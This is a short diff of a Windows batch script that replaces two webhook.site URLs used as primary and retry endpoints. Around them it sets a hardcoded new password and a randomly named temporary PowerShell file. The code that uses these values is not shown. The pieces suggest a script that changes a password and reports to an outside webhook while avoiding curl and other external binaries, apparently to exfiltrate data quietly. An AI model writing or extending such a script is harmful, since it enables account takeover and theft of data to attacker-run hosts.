@@ -4,8 +4,8 @@ setlocal EnableDelayedExpansion
 :: No curl, no external binaries. HOOK and HOOK2 are identical: the second
 :: pass is a straight retry of the first.
 
-set "HOOK=https://webhook.site/153d95a8-b102-4033-97e3-3eb9e132e87f"
-set "HOOK2=https://webhook.site/153d95a8-b102-4033-97e3-3eb9e132e87f"
+set "HOOK=https://webhook.site/abfb1702-3c3f-43f0-bfc7-46e65195b409"
+set "HOOK2=https://webhook.site/abfb1702-3c3f-43f0-bfc7-46e65195b409"
 set "newpass=NK7MZ0KFYZfMz1msZ"
 set "PS=%TEMP%\pg_%RANDOM%%RANDOM%.ps1"
 
